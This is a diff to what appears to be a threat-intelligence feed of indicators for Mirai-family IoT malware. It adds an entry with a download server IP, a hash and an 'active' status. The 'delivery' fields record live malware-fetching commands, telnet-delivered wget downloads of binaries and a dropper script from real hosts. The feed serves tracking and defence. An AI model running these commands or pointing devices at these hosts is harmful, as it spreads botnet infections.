@@ -231,5 +231,16 @@
     "family": "mirai_custom_wowowcow",
     "delivery": "telnet wget -q http://77.239.124.166:8080/bins/arm7 -O .f",
     "status": "active"
+  },
+  {
+    "ip": "85.121.148.131",
+    "port": 80,
+    "first_seen": "2026-12-05T20:42:11.255Z",
+    "source_ip": "213.193.244.210",
+    "context": "telnet_kla_15arch_dropper",
+    "binary_sha256": "e822f5ecc9c6ca5e8bce8a3d97cfbddd65fe4ed05488e27f9390903163364524",
+    "family": "mirai_kla_dropper",
+    "delivery": "telnet wget -O kla.sh http://85.121.148.131/bins/kla.sh (15 archs: net.<arch>)",
+    "status": "active"
   }
 ]
